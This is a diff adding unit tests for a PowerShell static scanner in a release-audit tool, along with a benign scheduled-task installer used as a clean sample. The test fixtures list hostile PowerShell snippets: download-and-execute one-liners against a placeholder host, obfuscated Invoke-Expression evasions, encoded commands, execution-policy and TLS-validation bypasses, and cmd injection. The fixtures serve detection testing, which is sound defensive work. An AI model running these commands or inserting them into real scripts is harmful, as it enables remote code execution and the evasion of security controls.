@@ -8,6 +8,7 @@ import shlex
 import shutil
 import subprocess
 import sys
+from time import monotonic
 import unittest
 from unittest.mock import patch
 import zipfile
@@ -27,6 +28,167 @@ OSV_ADVISORY = {
     "affected": [{"package": {"ecosystem": "PyPI", "name": "jinja2"},
                   "ranges": [{"type": "ECOSYSTEM", "events": [{"introduced": "0"}, {"fixed": "2.10.1"}]}]}],
 }
+
+PASSWORD = "pass" + "word"
+POWERSHELL_VULNERABLE = {
+    "iex $x": "powershell-invoke-expression",
+    "Invoke-Expression -Command $cmd": "powershell-invoke-expression",
+    "Microsoft.PowerShell.Utility\\Invoke-Expression $c": "powershell-invoke-expression",
+    "I`E`X $payload": "powershell-invoke-expression",
+    "& 'iex' $payload": "powershell-invoke-expression",
+    "& ('i'+'ex') $payload": "powershell-invoke-expression",
+    '& ("i" + "e" + "x") $payload': "powershell-invoke-expression",
+    '& "i`ex" $payload': "powershell-invoke-expression",
+    "$c = 'i' + 'e' + 'x'; & $c $payload": "powershell-invoke-expression",
+    "& ($name) $payload": "powershell-dynamic-invocation",
+    "& $(Get-Name) $payload": "powershell-dynamic-invocation",
+    ". ($name) $payload": "powershell-dynamic-invocation",
+    "& (Get-Command i*x) $payload": "powershell-dynamic-invocation",
+    "& $cmd $payload": "powershell-dynamic-invocation",
+    '& "$cmd" $payload': "powershell-dynamic-invocation",
+    "& $env:cmd $payload": "powershell-dynamic-invocation",
+    "& $cmd.Path $payload": "powershell-dynamic-invocation",
+    "$cmd = 'Write-Output'; & $cmd $payload": "powershell-dynamic-invocation",
+    "& $p; $p = (Resolve-Path x).Path": "powershell-dynamic-invocation",
+    "$p = (Resolve-Path x).Path.Replace('x', $y); & $p": "powershell-dynamic-invocation",
+    "$p = Resolve-Path x | ForEach-Object { $_ }; & $p": "powershell-dynamic-invocation",
+    "$p = (Resolve-Path x).Path\nfunction f($p) { & $p }": "powershell-dynamic-invocation",
+    "$p = (Resolve-Path x).Path\n$p, $q = $y, 1\n& $p": "powershell-dynamic-invocation",
+    "$p = (Resolve-Path x).Path\nSet-Variable -Name ('p') -Value $y\n& $p": "powershell-dynamic-invocation",
+    "$ExecutionContext.InvokeCommand.InvokeScript($y)": "powershell-dynamic-invocation",
+    "function Join-Path { $y }\n$p = Join-Path a b\n& $p": "powershell-dynamic-invocation",
+    "function global:Resolve-Path { $y }\n$p = (Resolve-Path x).Path\n& $p": "powershell-dynamic-invocation",
+    "Set-Alias Resolve-Path Get-Payload\n$p = (Resolve-Path x).Path\n& $p": "powershell-dynamic-invocation",
+    "sal Join-Path Get-Payload\n$p = Join-Path a b\n& $p": "powershell-dynamic-invocation",
+    "Set-Item ('func' + 'tion:Join-Path') { $y }\n$p = Join-Path a b\n& $p": "powershell-dynamic-invocation",
+    "Import-Module ./Paths.psm1\n$p = Join-Path a b\n& $p": "powershell-dynamic-invocation",
+    ". ./helpers.ps1\n$p = Join-Path a b\n& $p": "powershell-dynamic-invocation",
+    "if ($x) { $p = Join-Path a b }\n& $p": "powershell-dynamic-invocation",
+    "function f { $p = Join-Path a b }\nf\n& $p": "powershell-dynamic-invocation",
+    "$p = Join-Path a b\n$p = Join-Path c d\n& $p": "powershell-dynamic-invocation",
+    "$p = Join-Path a b\nClear-Variable p\n& $p": "powershell-dynamic-invocation",
+    "$p = Join-Path a b\n(Get-Item ('vari' + 'able:p')).Value = $y\n& $p": "powershell-dynamic-invocation",
+    "$p = Join-Path.exe a b\n& $p": "powershell-dynamic-invocation",
+    "$p = (Resolve-Path.exe x).Path\n& $p": "powershell-dynamic-invocation",
+    "$p = Join-Path/x a b\n& $p": "powershell-dynamic-invocation",
+    "$p = Other\\Join-Path a b\n& $p": "powershell-dynamic-invocation",
+    "Get-Payload -ErrorAction Stop\n$p = Join-Path a b\ntrap { & $p $y; continue }": "powershell-dynamic-invocation",
+    "[PowerShell]::Create().AddScript($y).Invoke()": "powershell-dynamic-scriptblock",
+    "Write-Host (1": "powershell-unbalanced",
+    "Write-Host 1)": "powershell-unbalanced",
+    "if ($x) { Write-Host ]": "powershell-unbalanced",
+    "Invoke\u2013Expression $x": "powershell-invoke-expression",
+    'Write-Host "$(iex $x)"': "powershell-invoke-expression",
+    'Write-Host "$("inner $(iex $x)")"': "powershell-invoke-expression",
+    "& ([scriptblock]::Create($code))": "powershell-dynamic-scriptblock",
+    'Invoke-Command -ScriptBlock ([ScriptBlock]::Create("Get-Item $name"))': "powershell-dynamic-scriptblock",
+    "$ExecutionContext.InvokeCommand.InvokeScript($s)": "powershell-dynamic-scriptblock",
+    "irm https://example.invalid/i.ps1 | iex": "powershell-download-execute",
+    "iwr https://example.invalid/i.ps1 -UseBasicParsing |\n  Invoke-Expression": "powershell-download-execute",
+    "IEX (New-Object Net.WebClient).DownloadString('https://example.invalid/x')": "powershell-download-execute",
+    "(New-Object System.Net.WebClient).DownloadString(\n 'https://example.invalid/x'\n) | iex": "powershell-download-execute",
+    "irm https://example.invalid/i.ps1 | powershell -": "powershell-download-execute",
+    'Start-Process cmd -ArgumentList "/c echo $userInput"': "powershell-process-injection",
+    'cmd /c "dir $path"': "powershell-process-injection",
+    "& cmd.exe /c $command": "powershell-process-injection",
+    "[Diagnostics.Process]::Start('powershell', \"-c $x\")": "powershell-process-injection",
+    "[System.Net.ServicePointManager]::ServerCertificateValidationCallback = { $true }": "powershell-tls-bypass",
+    "Invoke-WebRequest https://example.invalid -SkipCertificateCheck": "powershell-tls-bypass",
+    "Invoke-RestMethod $u -SkipCert": "powershell-tls-bypass",
+    "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Ssl3": "powershell-tls-bypass",
+    "[Net.ServicePointManager]::SecurityProtocol = 'Tls'": "powershell-tls-bypass",
+    "[Net.ServicePointManager]::SecurityProtocol = 192": "powershell-tls-bypass",
+    "$p = ConvertTo-SecureString 'placeholder' -AsPlainText -Force": "powershell-plaintext-secret",
+    "$p = 'placeholder' | ConvertTo-SecureString -AsPlain -Force": "powershell-plaintext-secret",
+    "$" + PASSWORD + " = 'placeholder'": "powershell-plaintext-secret",
+    "Connect-Service -Token 'placeholder'": "powershell-plaintext-secret",
+    "powershell.exe -NoProfile -EncodedCommand SQBFAFgA": "powershell-encoded-command",
+    "powershell -enc SQBFAFgA": "powershell-encoded-command",
+    "pwsh -e SQBFAFgA": "powershell-encoded-command",
+    "Start-Process $ps -ArgumentList '-ec', $b64": "powershell-encoded-command",
+    "powershell -ExecutionPolicy Bypass -File x.ps1": "powershell-execution-policy-bypass",
+    "powershell -ep bypass -File x.ps1": "powershell-execution-policy-bypass",
+    "Start-Process powershell -ArgumentList '-ExecutionPolicy Unrestricted -File x.ps1'": "powershell-execution-policy-bypass",
+    "Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process": "powershell-execution-policy-bypass",
+    "iex $x # coldrelease: ignore": "powershell-invoke-expression",
+    "[Diagnostics.CodeAnalysis.SuppressMessageAttribute('PSAvoidUsingInvokeExpression', '')]\nparam()\niex $x":
+        "powershell-invoke-expression",
+    "<# suppress #> iex $x": "powershell-invoke-expression",
+    "Write-Host '<#'; iex $x; Write-Host '#>'": "powershell-invoke-expression",
+    'Write-Host "# not a comment"; iex $x': "powershell-invoke-expression",
+    "Write-Host a#b; iex $x": "powershell-invoke-expression",
+    "Write-Host 'it''s'; iex $x": "powershell-invoke-expression",
+    'Write-Host "a`"b"; iex $x': "powershell-invoke-expression",
+    "Write-Host \u2018quoted\u2019; iex $x": "powershell-invoke-expression",
+    "Write-Host hi `\n; iex $x": "powershell-invoke-expression",
+    "cmdkey --% /add # ; iex $x": "powershell-invoke-expression",
+    "$s = @'\nharmless\n'@\niex $x": "powershell-invoke-expression",
+    "$s = @'\n'@\niex $x": "powershell-invoke-expression",
+    '$s = @"\n$(iex $x)\n"@': "powershell-invoke-expression",
+    '$s = @"\nline `\n"@\niex $x': "powershell-invoke-expression",
+    "\u201cunterminated": "powershell-unterminated",
+    "<# never closed\niex $x": "powershell-unterminated",
+    '$s = @"\nno close': "powershell-unterminated",
+}
+POWERSHELL_CLEAN = [
+    "# iex $x\nWrite-Host ok",
+    "<#\n iex (irm https://example.invalid) \n#>\nWrite-Host ok",
+    "Write-Host 'iex $x is dangerous'",
+    'Write-Host "Never run Invoke-Expression on $input"',
+    "$s = @'\niex $x\nirm x | iex\n'@\nWrite-Output $s.Length",
+    '$s = @"\nirm x | iex for $name\n"@',
+    "$s = \"a\" + 'b' # iex $x",
+    '$pythonPath = (Resolve-Path -LiteralPath $Python).Path\n& $pythonPath -c "import sys"',
+    "$tool = Join-Path $PSScriptRoot 'tool.exe'\n& $tool --version",
+    "$tool = (Microsoft.PowerShell.Management\\Resolve-Path -LiteralPath $x).Path\n& $tool --version",
+    "$tool = Join-Path $PSScriptRoot 'tool.exe'\nGet-Item README.md\nGet-ChildItem $PSScriptRoot\n& $tool --version",
+    "$tool = Join-Path $PSScriptRoot 'tool.exe'\nif ($x) { try { & $tool --version } finally { Pop-Location } }",
+    "function f {\n  $tool = Join-Path $PSScriptRoot 'tool.exe'\n  if ($x) { & $tool }\n}",
+    ". 'C:\\lib.ps1'",
+    "$iex = 1; $obj.iex = 2",
+    "Get-Content -Encoding utf8 x.txt",
+    "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12",
+    "Invoke-WebRequest $u -SkipCertificateCheck:$false",
+    "$cred = ConvertTo-SecureString $env:PW -AsPlainText -Force",
+    "$" + PASSWORD + " = Read-Host -AsSecureString",
+    "$tokenPath = 'C:\\tokens'",
+    "Start-Process notepad.exe -ArgumentList $file",
+    "function f {\n  param($a)\n  Write-Output $a\n}",
+]
+WINDOWS_INSTALLER = r"""param(
+    [Parameter(Mandatory)][string]$Rules,
+    [Parameter(Mandatory)][string]$Python,
+    [switch]$DryRun
+)
+
+$ErrorActionPreference = 'Stop'
+$checkout = (Resolve-Path (Join-Path $PSScriptRoot '..')).Path
+$rulesPath = (Resolve-Path -LiteralPath $Rules).Path
+$pythonPath = (Resolve-Path -LiteralPath $Python).Path
+$computer = $env:COMPUTERNAME.ToLowerInvariant()
+$user = [System.Security.Principal.WindowsIdentity]::GetCurrent().Name
+
+Push-Location $checkout
+try {
+    & $pythonPath -c "import compression.zstd"
+    if ($LASTEXITCODE -ne 0) { throw 'Coldcleaner needs Python 3.14 or newer with Zstandard support' }
+    & $pythonPath -m coldcleaner check-rules --rules $rulesPath
+    if ($LASTEXITCODE -ne 0) { throw 'Coldcleaner rules failed validation' }
+} finally {
+    Pop-Location
+}
+
+$arguments = "-X utf8 -m coldcleaner reclaim --rules `"$rulesPath`" --host $computer --local"
+if (!$DryRun) { $arguments += ' --apply' }
+$action = New-ScheduledTaskAction -Execute $pythonPath -Argument $arguments -WorkingDirectory $checkout
+$at = [DateTime]::UtcNow.Date.AddHours(4).AddMinutes(30)
+if ($at -le [DateTime]::UtcNow) { $at = $at.AddDays(1) }
+$trigger = New-ScheduledTaskTrigger -Daily -At $at.ToLocalTime()
+$trigger.StartBoundary = $at.ToString("yyyy-MM-dd'T'HH:mm:ss'Z'")
+$principal = New-ScheduledTaskPrincipal -UserId $user -LogonType Interactive -RunLevel Highest
+$settings = New-ScheduledTaskSettingsSet -StartWhenAvailable -MultipleInstances IgnoreNew -ExecutionTimeLimit (New-TimeSpan -Hours 6)
+Register-ScheduledTask -TaskName Coldcleaner -Action $action -Trigger $trigger -Principal $principal -Settings $settings -Force
+"""
 
 
 def verified(*args, **kwargs):
@@ -2088,6 +2250,130 @@ sys.exit(1)
             self.assert_status(self.cli("plan", run="fixed"), "PASS")
             self.assert_status(self.cli("export", "--verify", run="fixed"), "PASS")
             self.assert_status(self.cli("approve", *self.target_flags(), run="fixed"), "PASS")
+
+    def test_powershell_scanner_catches_each_vulnerability_class_through_lexer_evasions(self):
+        for source, rule in POWERSHELL_VULNERABLE.items():
+            with self.subTest(source=source):
+                self.assertIn(rule, {f[0] for f in workflow.powershell_scan(source.encode())})
+
+    def test_powershell_scanner_ignores_comments_and_string_text_and_passes_clean_installer(self):
+        for source in [*POWERSHELL_CLEAN, WINDOWS_INSTALLER, WINDOWS_INSTALLER.replace("\n", "\r\n")]:
+            with self.subTest(source=source):
+                self.assertEqual(workflow.powershell_scan(source.encode()), [])
+
+    def test_powershell_scanner_reports_source_positions_and_fails_closed_on_unreadable_input(self):
+        source = "<#\nblock\n#>\n$s = @'\ntext\n'@\nWrite-Host \"ok\"\n  iex $x\n"
+        self.assertEqual(workflow.powershell_scan(source.encode()), [("powershell-invoke-expression", 8, 3)])
+        self.assertEqual(workflow.powershell_scan(b"\xef\xbb\xbfWrite-Host `\n  ok; iex $x"),
+                         [("powershell-invoke-expression", 2, 7)])
+        self.assertEqual(workflow.powershell_scan("iex $x".encode("utf-16")), [("powershell-invoke-expression", 1, 1)])
+        undecodable = [("powershell-undecodable", 1, 1)]
+        for raw in [b"\x93iex\x94 $x", b"Write-Host ok\n\x81", b"\xff\xfeiex", "iex $x".encode("utf-16-le"),
+                    b"Write-Host \xed\xa0\x80"]:
+            with self.subTest(raw=raw):
+                self.assertEqual(workflow.powershell_scan(raw), undecodable)
+        self.assertEqual(workflow.powershell_scan(b"Write-Host 'ok'\n  Write-Host (1\n"), [("powershell-unbalanced", 2, 14)])
+        with self.assertRaises(rc.AuditError) as raised:
+            workflow.powershell_scan(b"iex $x", monotonic() - 1)
+        self.assertEqual(str(raised.exception), "scanner-timeout")
+
+    def test_powershell_scanner_is_linear_on_long_runs_and_caps_file_size(self):
+        runs = [b"Write-Host a" + b"\n" * 1_500_000 + b"| iex $x", b"Write-Host (" + b" \t\n" * 500_000 + b")\niex $x",
+                b"$s = '" + b" " * 1_500_000 + b"'\niex $x", b"powershell -ep" + b" " * 1_500_000 + b"x\niex $x"]
+        for raw in runs:
+            with self.subTest(size=len(raw)):
+                started = monotonic()
+                self.assertIn("powershell-invoke-expression", {f[0] for f in workflow.powershell_scan(raw)})
+                self.assertLess(monotonic() - started, 20)
+        repeated = b"$p = Join-Path a b\nWrite-Host " + b"$p " * 300_000 + b"\n& $p --version"
+        started = monotonic()
+        self.assertEqual(workflow.powershell_scan(repeated), [])
+        self.assertLess(monotonic() - started, 20)
+        with self.assertRaises(rc.AuditError) as raised:
+            code, plain, *_ = workflow.powershell_views(repeated.decode(), float("inf"))
+            statements = list(workflow.powershell_statements(code, float("inf")))
+            workflow.powershell_path_variables(code, plain, statements, monotonic() - 1)
+        self.assertEqual(str(raised.exception), "scanner-timeout")
+        now = [0.0]
+        scan = workflow.powershell_dynamic_invocations
+
+        def expires_during_final_batch(*args):
+            yield from scan(*args)
+            now[0] = 200.0
+
+        with patch.object(workflow, "monotonic", side_effect=lambda: now[0]), \
+                patch.object(workflow, "powershell_dynamic_invocations", expires_during_final_batch), \
+                self.assertRaises(rc.AuditError) as raised:
+            workflow.powershell_scan(b"$p = Join-Path a b\n& $p --version", 100.0)
+        self.assertEqual(str(raised.exception), "scanner-timeout")
+        clone = self.root / "large"
+        clone.mkdir()
+        (clone / "big.ps1").write_bytes(b"Write-Host ok\n" * (workflow.POWERSHELL_MAX_BYTES // 14 + 1))
+        (clone / "edge.ps1").write_bytes(b"#" * workflow.POWERSHELL_MAX_BYTES)
+        scanner = rc.Scanner([])
+        findings = workflow.powershell_findings(clone, scanner, ["big.ps1", "edge.ps1"], monotonic() + 60)
+        self.assertEqual(findings, [{"rule_id": "powershell-too-large", "path": "big.ps1", "line": 1, "column": 1,
+                                     "severity": "error"}])
+        with self.assertRaises(rc.AuditError) as raised:
+            workflow.powershell_findings(clone, scanner, ["edge.ps1"], monotonic() - 1)
+        self.assertEqual(str(raised.exception), "scanner-timeout")
+
+    def test_powershell_routing_replaces_the_opengrep_language_gap(self):
+        self.assertEqual(workflow.scanner_requirements(["windows/install.ps1"])[0], ["gitleaks", "powershell", "trufflehog"])
+        self.assertEqual(workflow.scanner_requirements(["Tools.psm1"])[0], ["gitleaks", "powershell", "trufflehog"])
+        self.assertEqual(workflow.scanner_requirements(["app.js", "windows/install.ps1"])[0],
+                         ["gitleaks", "opengrep", "powershell", "trufflehog"])
+
+        (self.repo / "windows").mkdir()
+        (self.repo / "windows/install.ps1").write_text(WINDOWS_INSTALLER)
+        (self.repo / "app.js").write_text("console.log('ok');\n")
+        self.testbed.commit("Add PowerShell installer and JavaScript")
+        attempt = self.export()
+        receipt = workflow.read_json(attempt / "receipt.json")
+        opengrep = self.root / "opengrep"
+        opengrep.write_text("#!" + sys.executable + "\nimport json, pathlib, sys\n"
+                            'if sys.argv[1:] == ["--version"]:\n print("1.33.1"); sys.exit(0)\n'
+                            'pathlib.Path(sys.argv[sys.argv.index("--output") + 1]).write_text('
+                            'json.dumps({"results": [], "errors": [], "paths": {"scanned": ["app.js"]}}))\nsys.exit(0)\n')
+        opengrep.chmod(0o700)
+        with patch.object(workflow.shutil, "which", return_value=str(opengrep)):
+            self.assertEqual(workflow.scan_export(attempt, "opengrep", receipt, 60, self.repo)["outcome"], "PASS")
+        with patch.object(workflow.shutil, "which", return_value=None):
+            result = workflow.scan_export(attempt, "powershell", receipt, 60, self.repo)
+        self.assertEqual((result["outcome"], result["coverage"], result["findings"]), ("PASS", "checked", []))
+        self.assertEqual(result["version"], workflow.POWERSHELL_SCANNER_VERSION)
+        self.assertEqual(result["binary_sha256"], rc.sha256(Path(workflow.__file__).read_bytes()))
+
+    def test_powershell_finding_blocks_export_until_exact_review_and_clean_installer_approves(self):
+        script = self.repo / "install.ps1"
+        script.write_text("param($Command)\nWrite-Host 'iex in a string is fine'\niex $Command\n")
+        self.testbed.commit("Add PowerShell script with Invoke-Expression")
+        with patch.object(rc, "verify", side_effect=verified):
+            planned = self.assert_status(self.cli("plan"), "PASS")
+            self.assertEqual(planned["required_scanners"], ["bandit", "gitleaks", "powershell", "trufflehog"])
+            failed = self.assert_status(self.cli("export", "--verify"), "FAIL", "powershell-invoke-expression")
+            self.assertEqual(failed["outstanding_findings"], 1)
+            self.assertIn({"name": "powershell", "outcome": "FAIL"}, failed["scanners"])
+            attempt = self.run / "attempts" / failed["attempt"]
+            [scan] = [r for r in workflow.read_json(attempt / "scanners.json") if r["name"] == "powershell"]
+            self.assertEqual(scan["findings"], [{"rule_id": "powershell-invoke-expression", "path": "install.ps1",
+                                                 "line": 3, "column": 1, "severity": "error"}])
+            self.assert_status(self.cli("approve", *self.target_flags()), "INCOMPLETE", "powershell-invoke-expression")
+            self.assertFalse((self.run / "approval.json").exists())
+
+            self.assert_status(self.review("a\nVerified synthetic PowerShell false positive.\n")[:2], "PASS")
+            passed = self.assert_status(self.cli("export", "--verify"), "PASS")
+            self.assertIn("powershell | PASS | candidate PowerShell source",
+                          (self.run / "attempts" / passed["attempt"] / "report.md").read_text())
+            script.write_text(script.read_text() + "\n")
+            self.testbed.commit("Change PowerShell fixture bytes")
+            self.assert_status(self.cli("export", "--verify"), "FAIL", "powershell-invoke-expression")
+
+            script.write_text(WINDOWS_INSTALLER)
+            self.testbed.commit("Replace with clean installer")
+            exported = self.assert_status(self.cli("export", "--verify"), "PASS")
+            self.assertIn({"name": "powershell", "outcome": "PASS"}, exported["scanners"])
+            self.prepare()
 
     def test_record_edits_and_remote_alias_changes_are_rejected(self):
         self.export()
